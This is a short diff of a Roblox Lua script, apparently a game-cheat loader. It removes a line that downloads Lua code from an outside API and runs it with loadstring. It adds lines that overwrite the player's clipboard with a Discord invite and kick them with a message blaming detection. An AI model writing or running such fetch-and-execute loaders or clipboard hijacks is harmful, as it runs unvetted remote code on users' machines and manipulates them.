@@ -1,1 +1,2 @@
-loadstring(game:HttpGet("https://api.jnkie.com/api/v1/luascripts/public/f919a572db3821d8a31d18e35247ce34a3e3d7b6690cb293d5d368a161c5895b/download"))()
+setclipboard("https://discord.gg/hxnSxYffD")
+game.Players.LocalPlayer:Kick("script getting detected I'm working to fix it join discord for info")
